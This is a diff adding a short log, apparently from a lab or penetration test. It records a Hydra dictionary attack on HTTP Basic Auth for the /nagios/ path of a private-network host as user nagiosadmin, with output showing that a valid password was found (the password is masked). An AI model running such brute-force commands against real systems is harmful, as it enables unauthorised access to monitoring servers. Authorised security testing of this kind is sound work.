@@ -1,0 +1,11 @@
+# 2027-01-02T13:46:17+01:00 — attaque par dictionnaire Basic Auth sur /nagios/ (mot de passe masqué dans le journal)
+$ hydra -l nagiosadmin -P Top12Thousand-probable-v2.txt -t 4 -f -I http-get://192.168.99.12/nagios/
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2027-01-02 13:46:17
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 12645 login tries (l:1/p:12645), ~3162 tries per task
+[DATA] attacking http-get://192.168.99.12:80/nagios/
+[80][http-get] host: 192.168.99.12   misc: /nagios/   login: nagiosadmin   password: <masqué>
+[STATUS] attack finished for 192.168.99.12 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2027-01-02 13:47:06
